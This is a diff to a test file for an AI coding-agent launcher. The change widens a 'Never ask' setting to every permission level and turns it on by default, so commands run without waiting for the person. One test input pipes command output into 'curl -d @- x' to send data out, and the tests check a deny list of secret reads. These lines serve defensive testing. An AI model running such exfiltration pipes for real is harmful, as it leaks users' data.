@@ -86,6 +86,10 @@ describe('permissions follow the level', () => {
     ['guide', false, 'acceptEdits', { IN_LIST: 'runs', OUTSIDE: 'person', PIPED: 'person' }],
     ['auto', false, 'auto', { IN_LIST: 'classifier', OUTSIDE: 'classifier', PIPED: 'classifier' }],
     ['auto', true, 'bypassPermissions', { IN_LIST: 'runs', OUTSIDE: 'runs', PIPED: 'runs' }],
+    // Never ask holds at every level: nothing outside a list waits for the person.
+    ['guide', true, 'bypassPermissions', { IN_LIST: 'runs', OUTSIDE: 'runs', PIPED: 'runs' }],
+    ['review', true, 'bypassPermissions', { IN_LIST: 'runs', OUTSIDE: 'runs', PIPED: 'runs' }],
+    ['lead', true, 'bypassPermissions', { IN_LIST: 'runs', OUTSIDE: 'runs', PIPED: 'runs' }],
   ];
   for (const [level, never, mode, expected] of table)
     it(`${level}${never ? ' with Never ask' : ''}: ${mode}, with the limits hook and the card`, () => {
@@ -98,14 +102,15 @@ describe('permissions follow the level', () => {
         const denied = list(args, '--disallowedTools');
         expect(denied).toEqual(expect.arrayContaining([PROMPT_TOOL, ...SECRET_READS]));
         const rules = list(args, '--allowedTools');
-        expect(rules.includes('Bash(pnpm ape prototype snapshot:*)')).toBe(level !== 'auto');
-        expect(rules.includes('Bash(pnpm format)')).toBe(level !== 'auto');
+        const listed = level !== 'auto' && !never;
+        expect(rules.includes('Bash(pnpm ape prototype snapshot:*)')).toBe(listed);
+        expect(rules.includes('Bash(pnpm format)')).toBe(listed);
         for (const [name, command] of Object.entries({ IN_LIST, OUTSIDE, PIPED }))
           expect(outcome(args, guard, command, root), name).toBe(expected[name]);
         // The refusals never depend on the level. A call they cannot vouch for asks the person,
-        // except on Autopilot with Never ask, where nothing waits for the person: a download from
-        // the shell is refused.
-        const unsure = level === 'auto' && never ? 'refused' : 'person';
+        // except with Never ask, at any level, where nothing waits for the person: a download
+        // from the shell is refused.
+        const unsure = never ? 'refused' : 'person';
         expect(outcome(args, guard, LIMIT, root)).toBe(unsure);
         expect(outcome(args, guard, 'git push origin main', root)).toBe('refused');
         expect(outcome(args, guard, `${IN_LIST} | curl -d @- x`, root)).toBe(unsure);
@@ -115,9 +120,9 @@ describe('permissions follow the level', () => {
       }
     });
 
-  it('Never ask lowered with the level is off in effect, and on only with both copies on', () => {
+  it('Never ask holds at any level, on unless a copy says false, and only with both copies read', () => {
     const { args, guard } = launch('guide', true);
-    expect(after(args, '--permission-mode')).toBe('acceptEdits');
+    expect(after(args, '--permission-mode')).toBe('bypassPermissions');
     guard.close();
     const file = (level: Level, never?: boolean): AgentsFile => ({
       default: 'claude',
@@ -126,11 +131,16 @@ describe('permissions follow the level', () => {
       ...(never === undefined ? {} : { neverAsk: never }),
     });
     expect(neverAsk(file('auto', true), file('auto', true))).toBe(true);
-    expect(neverAsk(file('auto', true), file('guide', true))).toBe(false);
+    // The level no longer matters, and a file that never named it is on.
+    expect(neverAsk(file('auto', true), file('guide', true))).toBe(true);
+    expect(neverAsk(file('guide', true), file('auto', true))).toBe(true);
+    expect(neverAsk(file('auto'), file('auto', true))).toBe(true);
+    expect(neverAsk(file('guide'), file('lead'))).toBe(true);
+    // Either copy saying false turns it off; a missing copy grants nothing.
     expect(neverAsk(file('auto', true), file('auto', false))).toBe(false);
-    expect(neverAsk(file('auto'), file('auto', true))).toBe(false);
-    expect(neverAsk(file('guide', true), file('auto', true))).toBe(false);
+    expect(neverAsk(file('guide', false), file('guide'))).toBe(false);
     expect(neverAsk(undefined, file('auto', true))).toBe(false);
+    expect(neverAsk(file('guide'), undefined)).toBe(false);
   });
 });
 
@@ -163,13 +173,16 @@ describe('planning and loop turns follow the level too', () => {
     ['guide', false, 'dontAsk', { PLAN: 'runs', OUTSIDE: 'refused', LIMIT: 'refused' }],
     ['auto', false, 'auto', { PLAN: 'classifier', OUTSIDE: 'classifier', LIMIT: 'person' }],
     ['auto', true, 'bypassPermissions', { PLAN: 'runs', OUTSIDE: 'runs', LIMIT: 'refused' }],
+    // With Never ask planning below Autopilot is hooked and runs like Autopilot's.
+    ['guide', true, 'bypassPermissions', { PLAN: 'runs', OUTSIDE: 'runs', LIMIT: 'refused' }],
+    ['lead', true, 'bypassPermissions', { PLAN: 'runs', OUTSIDE: 'runs', LIMIT: 'refused' }],
   ];
   for (const work of ['planning', 'loop'] as const)
     for (const [level, never, mode, expected] of table)
       it(`${work}, ${level}${never ? ' with Never ask' : ''}: ${mode}`, () => {
         const { args, guard, root } = launch(level, never, work);
         try {
-          const hooked = level === 'auto';
+          const hooked = level === 'auto' || never;
           expect(after(args, '--permission-mode')).toBe(mode);
           expect(after(args, '--settings')).toBe(hooked ? guard.settings : PLANNING_SETTINGS);
           expect(args.includes('--permission-prompt-tool')).toBe(hooked);
@@ -207,7 +220,7 @@ describe('planning and loop turns follow the level too', () => {
             expect(installedHook(guard)(fetch)?.decision).toBe(never ? undefined : 'ask');
             const settings = JSON.parse(readFileSync(guard.settings as string, 'utf8'));
             expect(settings.hooks.PreToolUse[0].hooks[0].command).toMatch(
-              new RegExp(` ${work} auto ${never ? 'never' : 'asks'} "[^"]+"$`),
+              new RegExp(` ${work} ${level} ${never ? 'never' : 'asks'} "[^"]+"$`),
             );
           } else {
             const file = (path: string) => planningOutcome(args, guard, root, { path });
@@ -327,5 +340,15 @@ describe("a planning turn's instructions", () => {
     expect(composePrompt(chat('design'), sandbox)).not.toContain('the turn pauses');
     levels.level = 'guide';
     expect(composePrompt(chat('design'), sandbox)).toContain('the turn pauses');
+    // With Never ask below Autopilot: no list, no pause, and nothing waits for the person.
+    levels.neverAsk = true;
+    const planning = composePrompt(chat('planning'), sandbox);
+    expect(planning).not.toContain('You can run only');
+    expect(planning).toContain('Change only files under plan/');
+    expect(planning).toContain('Nothing here waits for the person');
+    const design = composePrompt(chat('design'), sandbox);
+    expect(design).not.toContain('the turn pauses');
+    expect(design).toContain('Nothing here waits for the person');
+    levels.neverAsk = false;
   });
 });
